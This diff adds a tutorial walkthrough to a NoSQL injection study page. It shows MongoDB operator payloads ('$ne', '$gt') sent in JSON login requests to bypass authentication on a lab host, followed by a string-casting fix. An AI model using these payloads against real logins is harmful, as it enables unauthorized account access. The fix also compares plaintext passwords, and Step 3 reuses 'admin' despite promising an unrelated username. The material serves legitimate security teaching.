@@ -189,6 +189,92 @@ Drill in the [Chaining playbook](../chaining/).
 4. How can NoSQL injection reach code execution?
 5. How would you exploit a blind NoSQL injection conceptually?
 
+## Practical walkthrough: operator injection against a MongoDB-backed login
+
+No completed personal lab is linked here yet — this walks the standard MongoDB operator-injection technique the Deep dive section above describes, as a concrete PoC rather than only in the abstract. It maps directly onto PortSwigger's own NoSQL injection labs (linked below) if you want to reproduce it hands-on.
+
+### Step 1: identify a JSON-bodied login and test for object acceptance
+
+A typical vulnerable login takes a JSON body and passes both fields straight into a MongoDB query with no type enforcement:
+
+```http
+POST /login HTTP/1.1
+Host: shop.lab.test
+Content-Type: application/json
+
+{"username":"admin","password":"wrongpassword"}
+```
+
+```http
+HTTP/1.1 401 Unauthorized
+
+{"error":"invalid credentials"}
+```
+
+That's the baseline failure. The question is whether `password` is enforced as a string before it reaches the query — and the only way to find out is to try sending something that isn't one.
+
+### Step 2: replace the password value with an operator object
+
+Instead of a string, we send a JSON object using MongoDB's `$ne` (not-equal) operator as the value of `password`:
+
+```http
+POST /login HTTP/1.1
+Host: shop.lab.test
+Content-Type: application/json
+
+{"username":"admin","password":{"$ne":null}}
+```
+
+If the backend does something structurally equivalent to this — passing the parsed body straight into a query with no type coercion first —
+
+```javascript
+const user = await db.users.findOne({ username: req.body.username, password: req.body.password });
+```
+
+— then the resulting query becomes "find a user named admin whose password is not equal to null," which is true for any account that has a password set at all:
+
+```http
+HTTP/1.1 200 OK
+
+{"status":"ok","user":"admin","role":"administrator"}
+```
+
+The login succeeded without ever supplying a valid password. Nothing about the *username* needed to be guessed or brute-forced — the vulnerability lives entirely in how the `password` field's type was (not) enforced.
+
+### Step 3: confirm it's the operator, not a credentials leak
+
+To rule out a coincidence (a genuinely blank password, a default account), repeat the same request with an unrelated username and a `$gt` (greater-than, against an empty string — true for any non-empty password) operator instead:
+
+```http
+POST /login HTTP/1.1
+Host: shop.lab.test
+Content-Type: application/json
+
+{"username":"admin","password":{"$gt":""}}
+```
+
+```http
+HTTP/1.1 200 OK
+
+{"status":"ok","user":"admin","role":"administrator"}
+```
+
+A second, structurally different operator producing the same bypass confirms the finding: any comparison operator that evaluates to true for the real stored password works, which means the query's *logic*, not just its *data*, is attacker-controlled.
+
+### Why this works, and why it's easy to miss
+
+A body-parsing middleware (`express.json()` and equivalents) turns `{"password":{"$ne":null}}` into a real nested JavaScript object before application code ever sees it — there's no string-escaping step to audit, because nothing was ever a string. A developer scanning for SQL-injection-style string concatenation finds nothing, because there isn't any; the vulnerability is a missing type check, not a missing escape function. That's exactly the gap the Deep dive section's "object where a string was expected" framing is pointing at.
+
+### Fix, applied to this exact example
+
+```javascript
+const username = String(req.body.username);
+const password = String(req.body.password);   // {"$ne":null} becomes the literal string "[object Object]"
+const user = await db.users.findOne({ username, password });
+```
+
+Casting both fields to string before they reach the query means an operator object can never survive to become query structure — it collapses into a harmless, non-matching string value instead.
+
 ## Revision questions
 
 1. In NoSQL injection, your input crosses into what part of the query?
@@ -196,3 +282,4 @@ Drill in the [Chaining playbook](../chaining/).
 3. Does "we don't use SQL" make an app safe from injection? Why not?
 4. Name the three observability styles (same as SQLi).
 5. What datastore feature can turn NoSQL injection into RCE?
+6. Why does a body-parsing middleware make this vulnerability easy for a code reviewer to miss if they're only looking for string concatenation?
